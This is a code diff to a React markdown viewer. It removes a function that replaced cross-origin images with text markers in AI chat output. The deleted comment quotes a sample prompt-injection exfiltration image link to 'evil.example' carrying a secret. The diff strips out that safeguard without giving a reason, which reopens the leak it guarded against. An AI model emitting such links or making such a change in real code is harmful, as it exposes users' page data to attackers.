@@ -52,30 +52,6 @@ function sanitizeMarkdownHtml(dirty) {
   return DOMPurify.sanitize(dirty, MARKDOWN_SANITIZE_CONFIG)
 }
 
-// Replace every cross-origin <img> with a plain-text marker. Used where the
-// markdown comes from somewhere an attacker can steer, such as LLM output in
-// the AI chat: an image loads automatically, so a prompt-injected
-// `![](https://evil.example/?d=<secret>)` would otherwise leak page content
-// the moment the answer renders. Same-origin media (/api/media/...) is kept.
-function stripExternalImages(html, label) {
-  const tpl = document.createElement('template')
-  tpl.innerHTML = html
-  tpl.content.querySelectorAll('img').forEach((img) => {
-    let url
-    try {
-      url = new URL(img.getAttribute('src') || '', window.location.href)
-    } catch {
-      url = null
-    }
-    if (url && url.origin === window.location.origin) return
-    const span = document.createElement('span')
-    span.className = 'external-image-blocked'
-    span.textContent = label(img.getAttribute('alt') || url?.hostname || '')
-    img.replaceWith(span)
-  })
-  return tpl.innerHTML
-}
-
 // Stable default so non-publicMode callers don't retrigger effects every render.
 const EMPTY_DIAGRAMS = Object.freeze({})
 
@@ -91,15 +67,13 @@ export default function MarkdownViewer({
   publicMode = false,
   diagrams = EMPTY_DIAGRAMS,
   onHeadings,
-  allowExternalImages = true,
 }) {
   const navigate = useNavigate()
   const { t } = useTranslation()
-  const html = useMemo(() => {
-    const safe = sanitizeMarkdownHtml(renderMarkdown(content || ''))
-    if (allowExternalImages) return safe
-    return stripExternalImages(safe, (name) => t('chat.externalImageBlocked', { name }))
-  }, [content, allowExternalImages, t])
+  const html = useMemo(
+    () => sanitizeMarkdownHtml(renderMarkdown(content || '')),
+    [content],
+  )
   const containerRef = useRef(null)
   const [lightboxSvg, setLightboxSvg] = useState(null)
   const [lightboxImg, setLightboxImg] = useState(null)
